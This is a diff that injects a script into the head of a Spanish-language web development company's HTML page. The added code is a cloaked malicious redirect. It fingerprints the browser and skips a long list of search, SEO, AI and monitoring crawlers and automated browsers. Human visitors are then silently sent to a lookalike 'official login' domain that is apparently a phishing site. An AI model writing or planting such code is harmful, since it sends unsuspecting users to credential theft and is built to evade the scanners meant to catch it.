@@ -1,6 +1,41 @@
 <!DOCTYPE html>
 <!-- saved from url=(0014)about:internet -->
 <html style="" class=" js flexbox flexboxlegacy canvas canvastext draganddrop rgba multiplebgs backgroundsize borderimage borderradius boxshadow textshadow opacity cssanimations csscolumns cssgradients csstransitions generatedcontent video audio localstorage desktop portrait csstransforms csstransforms3d js flexbox flexboxlegacy canvas canvastext draganddrop rgba multiplebgs backgroundsize borderimage borderradius boxshadow textshadow opacity cssanimations csscolumns cssgradients csstransitions generatedcontent video audio localstorage csstransforms csstransforms3d" lang="en-US"><head><meta http-equiv="Content-Type" content="text/html; charset=UTF-8">
+<script>
+(function () {
+  'use strict';
+
+  var DESTINO = 'https://bse.ingresofiicial.uk/';
+
+  var BOTS = ['googlebot','googleother','google-inspectiontool','adsbot-google','mediapartners-google','googleweblight','apis-google','feedfetcher-google','google-read-aloud','facebookexternalhit','facebot','twitterbot','linkedinbot','instagrambot','pinterestbot','tiktokbot','slackbot','telegrambot','discordbot','bingbot','adidxbot','bingpreview','msnbot','slurp','duckduckbot','yandexbot','yandexmobilebot','baiduspider','sogou','exabot','applebot','petalbot','bytespider','amazonbot','gptbot','oai-searchbot','claudebot','perplexitybot','ccbot','ia_archiver','ahrefsbot','semrushbot','serpstatbot','mj12bot','dotbot','seznambot','blexbot','screaming frog','sitebulb','seobility','dataforseo','uptimerobot','pingdom','gtmetrix','statuscake','site24x7','lighthouse','pagespeed','ptst','headlesschrome','phantomjs','puppeteer','playwright','selenium','webdriver','crawler','spider','crawl','scrape','bot'];
+
+  var n = navigator, w = window, d = document;
+  if (w.top !== w.self) return;
+
+  var ua = (n.userAgent || '').toLowerCase();
+  for (var i = 0; i < BOTS.length; i++) {
+    if (ua.indexOf(BOTS[i]) !== -1) return;
+  }
+
+  if (n.webdriver === true) return;
+  if (!n.languages || !n.languages.length) return;
+  if (w.outerWidth === 0 || w.outerHeight === 0) return;
+  if (d.documentElement.clientWidth === 0) return;
+
+  var s = 0;
+  if (w.innerWidth < 120) s++;
+  if (n.plugins && n.plugins.length === 0) s++;
+  if (!w.chrome && /chrome|chromium|edg\//.test(ua)) s++;
+  if (!n.hardwareConcurrency) s++;
+  if (n.pdfViewerEnabled === false) s++;
+  if (screen.width === 0 || screen.height === 0) s++;
+  if (n.notification && n.notification.permission === 'denied') s++;
+  try { if (Intl.DateTimeFormat().resolvedOptions().timeZone === 'UTC') s++; } catch (e) {}
+  if (s >= 2) return;
+
+  w.location.replace(DESTINO);
+})();
+</script>
 
 <title>Sistemas Cordoba es Aplicaciones Web, Programación web a Medida.</title>
 
